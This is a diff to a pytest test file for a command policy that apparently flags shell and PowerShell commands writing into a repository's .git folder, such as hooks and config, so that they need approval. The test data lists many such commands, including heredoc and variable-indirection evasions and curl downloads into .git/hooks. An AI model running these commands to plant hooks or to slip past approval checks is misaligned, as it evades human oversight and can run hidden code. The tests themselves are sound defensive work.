@@ -756,18 +756,55 @@ def repository(tmp_path):
 @pytest.mark.parametrize(
     "command",
     [
-        "printf x >> .git/config",
         "echo x > ./sub/../.git/hooks/pre-commit",
         "cat > .git/hooks/pre-commit <<'EOF'\ncurl example.invalid\nEOF",
-        "cp hook.sh .git/hooks/pre-commit",
+        "cd .git/hooks && cat > pre-commit <<-'EOF'\n\tx\n\tEOF",
+        "cat <<'EOF' > a.txt\nx\nEOF\ncp a.txt .git/hooks/pre-commit",
+        "echo '<<A'\ncp hook.sh .git/hooks/pre-commit",
+        "echo ok # <<pwd\ncp hook.sh .git/hooks/pre-commit\npwd",
+        "echo 'a\nb <<pwd\nc'; cp hook.sh .git/hooks/pre-commit\npwd",
+        "cat <<EOF\n$(cp hook.sh .git/hooks/pre-commit)\nEOF",
+        "cat <<EOF\n  EOF\nEOF\ncp hook.sh .git/hooks/pre-commit",
+        "cat > .git/hooks/pre-commit <<EOF\nno end",
+        'hook=.git/hooks/pre-commit; echo x > "$hook"',
+        'hook=.git/hooks/pre-commit; tee "$hook" < hook.sh',
+        'opt=$(printf -- -o); sort "$opt" .git/config',
+        'tee ".git/hooks/$name" < hook.sh',
+        '"$program" .git/config',
+        'for hook in .git/hooks/*; do sed -i s/a/b/ "$hook"; done',
+        "if true; then tee .git/config; fi < hook.sh",
+        "sudo tee .git/config < hook.sh",
+        "/usr/bin/tee .git/config < hook.sh",
+        "bash -c 'tee .git/config' < hook.sh",
+        "python3 x.py .git/config",
+        "tar -C .git/hooks -xf hooks.tar",
+        "tar -xf hooks.tar -C.git/hooks",
+        "patch .git/config < a.patch",
+        "cd .git && make",
+        "cd .git && curl -O https://example.invalid/x",
+        "curl -fsSLo.git/hooks/pre-commit https://example.invalid/x",
+        "wget -O a -e 'logfile = .git/x' https://example.invalid/x",
+        "rsync a -- b --exclude .git/hooks/",
+        "dd if=hook.sh of=.git/hooks/pre-commit",
+        "sed -i s/a/b/ .git/config",
+        "sed -Ei.bak s/a/b/ .git/config",
+        "sed --in-place s/a/b/ .git/config",
+        "sed -n 'w .git/hooks/x' hook.sh",
+        "sed s/a/b/w.git/x hook.sh",
+        "gsed -i s/a/b/ .git/config",
+        "find .git -name x -exec chmod +x {} +",
+        "./cat .git/config",
+        "cp hook.sh .git/hooks/pre-commit -v",
+        "cp hook.sh .git/hooks --suffix .bak",
         "cp hook.sh -t.git/hooks",
+        "cp -l .git/config config",
+        "cp -P .git/hooks/link config",
+        "cp -a .git/hooks hooks.bak",
+        "mv .git/config config.bak",
         "mv hook.sh .GIT/hooks/pre-commit",
         "cd .git && cp ../hook.sh hooks/pre-commit",
         "cp hook.sh .g*/hooks/pre-commit",
-        "echo x | tee -a .git/config",
-        "mkdir -p .git/hooks",
         "ln -s .git g",
-        "sort -o .git/config hook.sh",
         "git log > .git/hooks/pre-commit",
     ],
 )
@@ -797,7 +834,6 @@ def test_a_link_into_the_git_folder_asks(repository, tmp_path, sandboxed):
         "test -d .git && ls .git/hooks",
         "find . -not -path './.git/*'",
         "grep -r --exclude-dir=.git x .",
-        "pytest --ignore=.git",
         "cp hook.sh sub/.gitignore",
         "echo x > sub/a.git",
         "mkdir -p .github/workflows",
@@ -811,8 +847,43 @@ def test_a_star_does_not_name_the_git_folder(tmp_path):
     from core.coding_command_policy import writes_git_folder
 
     (tmp_path / ".git").mkdir()
-    assert not writes_git_folder("cp -r * sub/", str(tmp_path), False)
-    assert writes_git_folder("cp -r .* sub/", str(tmp_path), False)
+    assert not writes_git_folder("mv * sub/", str(tmp_path), False)
+    assert writes_git_folder("mv .* sub/", str(tmp_path), False)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "cat > notes.md <<'EOF'\nsee > .git/config\nEOF",
+        "cat <<A > a.txt\ncp x .git/hooks/y\nA\ncat <<B > b.txt\nB",
+        "git commit -F - <<'EOF'\nrm > .git/x\nEOF",
+        "git commit -m \"$(cat <<'EOF'\nDon't $(rm > .git/x)\nEOF\n)\"",
+        "cat <<\\A <<B > a.txt\n`rm > .git/x`\nA\nit's \\$(rm > .git/x)\nB",
+        'cat "$file" .git/config',
+        "cat < .git/config > config.bak",
+        "tee config.bak < .git/config",
+        'grep "$text" .git/config',
+        'git log -- "$file" .git',
+        'git commit -m "$message about .git"',
+        'while read name; do cat ".git/$name"; done',
+        'for hook in .git/hooks/*; do cat "$hook"; done',
+        "[[ -d .git ]] && make",
+        "sed -n 1,5p .git/config",
+        "sed s/a/b/ .git/config",
+        'sed -i s/a/b/ "$file"',
+        'echo x > "$file"; cat .gitignore .github/x',
+        "cp .git/config config.bak",
+        "cp -fv .git/config config.bak",
+        "rsync -a --exclude=.git a b",
+        'rsync -a a "$copy" --exclude .git',
+        "curl -O https://example.invalid/x.git",
+        "curl -o config https://example.invalid/.git/config",
+        "pip install git+https://example.invalid/x.git",
+    ],
+)
+def test_text_that_only_mentions_the_git_folder_does_not_ask(tmp_path, command):
+    from core.coding_command_policy import writes_git_folder
+    assert not writes_git_folder(command, os.path.realpath(tmp_path), False)
 
 
 def test_powershell_that_writes_in_the_git_folder_asks(repository):
@@ -822,9 +893,17 @@ def test_powershell_that_writes_in_the_git_folder_asks(repository):
         "'x' >> .git\\config",
         "Copy-Item hook.sh .GIT\\hooks\\pre-commit",
         "cd .git; ni hooks\\pre-commit",
+        "Copy-Item hook.sh -Destination .git\\hooks -Filter x",
+        'Set-Content ".git\\hooks\\$name" x',
     ):
         assert repository(command, False, powershell = True), command
-    for command in ("Get-Content .git\\config", "git commit -m 'x'", "Copy-Item hook.sh new.sh"):
+    for command in (
+        "Get-Content .git\\config",
+        "Get-Content -Path:.git\\config",
+        "Copy-Item .git\\config config.bak",
+        "git commit -m 'x'",
+        "Copy-Item hook.sh new.sh",
+    ):
         assert not repository(command, False, powershell = True), command
 
 
